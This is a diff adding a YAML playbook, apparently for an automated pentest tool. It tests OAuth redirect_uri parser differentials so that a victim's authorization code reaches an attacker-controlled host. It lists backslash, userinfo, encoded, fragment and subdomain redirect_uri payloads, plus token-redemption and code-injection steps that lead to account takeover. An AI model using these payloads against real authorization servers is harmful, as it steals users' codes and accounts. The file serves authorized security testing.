@@ -1,0 +1,153 @@
+schema_version: "1.1.0"
+id: oauth-redirect-uri-parser-differential
+title: "OAuth redirect_uri parser differential: the server validates one host, the browser visits another"
+summary: >
+  Authorization servers that validate redirect_uri by PARSING it (host match, prefix or
+  subdomain rules) rather than exact string match can disagree with the browser, which
+  parses with WHATWG URL rules. The classic: a backslash ends the authority for the browser
+  but not for an RFC 3986-style parser, so http://attacker\@client.example/callback is
+  "client.example" to the server and "attacker" to the browser. The browser then delivers
+  the victim's code (or token, for implicit and hybrid flows) to the attacker. Also covers
+  userinfo, encoded characters, IDN, port and path-traversal variants.
+category: web-appsec
+tags: [oauth, oidc, redirect-uri, url-parser, parser-differential, account-takeover]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: >
+    Applies to an OAuth 2.0 / OIDC authorization endpoint whose redirect_uri the caller
+    controls and that accepts some variation of the registered URI (not an exact match).
+  required_signals:
+    - auth.oauth.present
+    - auth.oauth.redirect_uri_user_controlled
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+    description: The authorization server (issuer) base URL.
+  - name: client_id
+    type: string
+  - name: registered_uri
+    type: uri
+    description: A redirect_uri the server accepts for client_id (from the real login flow).
+  - name: attacker_host
+    type: string
+    description: A host you control (in a lab, any host that is not the client's).
+  - name: leaked_code
+    type: token
+    description: The authorization code the browser would deliver to attacker_host.
+
+workflow_start: map-oauth-flow
+steps:
+  - id: map-oauth-flow
+    intent: >
+      Capture a real login: the authorize URL (client_id, redirect_uri, response_type,
+      scope, state, PKCE), the discovery document, and whether the client is public (SPA,
+      mobile: no secret at the token endpoint) or confidential.
+    impact: read_only
+    consumes: [TARGET_URL]
+    payloads:
+      - "GET {{TARGET_URL}}/.well-known/openid-configuration   (or /.well-known/oauth-authorization-server)"
+    captures:
+      - name: client_id
+        from: derived
+      - name: registered_uri
+        from: derived
+    pivots:
+      on_completion: [baseline-validation]
+
+  - id: baseline-validation
+    intent: >
+      Learn how strict the check is, one change at a time: a foreign host (expect refusal),
+      the registered URI with an extra path or query, another port, a subdomain. If ANY
+      variation of the registered URI is accepted, the server parses rather than compares.
+    impact: read_only
+    consumes: [client_id, registered_uri]
+    payloads:
+      - "redirect_uri=https://{{attacker_host}}/callback   expect: refused"
+      - "redirect_uri={{registered_uri}}/extra , {{registered_uri}}?x=1 , {{registered_uri}}/../x"
+    success_indicators:
+      - kind: http
+        status: 400
+        match: "a foreign host is refused while some variation of the registered URI is accepted"
+        confidence: high
+    pivots:
+      on_success: [parser-variants]
+      on_failure: [done-negative]
+
+  - id: parser-variants
+    intent: >
+      Send redirect_uri values that the SERVER reads as the client's host and a BROWSER
+      reads as attacker_host. For each accepted one, resolve the Location header the way a
+      browser does (WHATWG URL parsing) and note where the code would go.
+    impact: read_only
+    consumes: [client_id, registered_uri, attacker_host]
+    payloads:
+      - "Backslash:  https://{{attacker_host}}\\@client.example/callback   (browser: host = attacker_host)"
+      - "Backslash in path:  https://client.example\\@{{attacker_host}}/callback   (the mirror image, for parsers that split on the first @)"
+      - "Userinfo:  https://client.example@{{attacker_host}}/callback   (validators that read the host before the @)"
+      - "Encoded:  https://{{attacker_host}}%5c@client.example/ , https://client.example%2f@{{attacker_host}}/ , %40 for @, %23 for #"
+      - "Fragment/query cut:  https://{{attacker_host}}#@client.example/callback , https://{{attacker_host}}?@client.example/callback"
+      - "Subdomain/suffix rules:  https://client.example.{{attacker_host}}/ , https://{{attacker_host}}/client.example/callback"
+      - "Path traversal to an open redirect on the client:  {{registered_uri}}/../redirect?url=https://{{attacker_host}}"
+    success_indicators:
+      - kind: http
+        status: 302
+        match: "accepted, and new URL(Location).host is attacker_host with the code in the query"
+        confidence: high
+        note: >
+          Judge the Location with browser rules, not by eye: Node's or a browser's URL parser
+          shows the host the code really goes to.
+    captures:
+      - name: leaked_code
+        from: response.headers.location
+    pivots:
+      on_success: [redeem-or-inject]
+      on_failure: [done-negative]
+
+  - id: redeem-or-inject
+    intent: >
+      Show the impact with a test victim account. Public client: redeem leaked_code at the
+      token endpoint with the same redirect_uri (no secret needed) and read userinfo.
+      Confidential client: inject the code into the client's own callback from your browser
+      (login as the victim), which works when the token request is bound to the client, not
+      to your session.
+    impact: state_changing
+    consumes: [leaked_code, client_id]
+    payloads:
+      - "POST {{TARGET_URL}}/token  grant_type=authorization_code&code={{leaked_code}}&client_id={{client_id}}&redirect_uri=<the accepted value>"
+      - "GET <client>/callback?code={{leaked_code}}&state=<your own state>   (confidential clients)"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "an access token or session for the victim test account"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal - the redirect_uri check and the browser disagree; the victim's code reaches the attacker.
+    impact: read_only
+
+  - id: done-negative
+    intent: >
+      Terminal - exact-match redirect_uri (or every variant refused). Note PKCE: it does not
+      stop a leaked code from being redeemed by a client that never used it, only by one
+      without the verifier (see oauth-pkce-downgrade).
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: labs/reference/oauth-redirect-uri-parser-differential.lab.mjs
+  date: "2026-12-06"
+
+references:
+  - "RFC 9700 (OAuth 2.0 Security Best Current Practice): exact redirect_uri matching"
+  - "WHATWG URL Standard: backslash as a path separator in special schemes"
+  - "Orange Tsai, A New Era of SSRF: Exploiting URL Parser in Trending Programming Languages (Black Hat USA 2017)"
+  - "CWE-601, CWE-436"
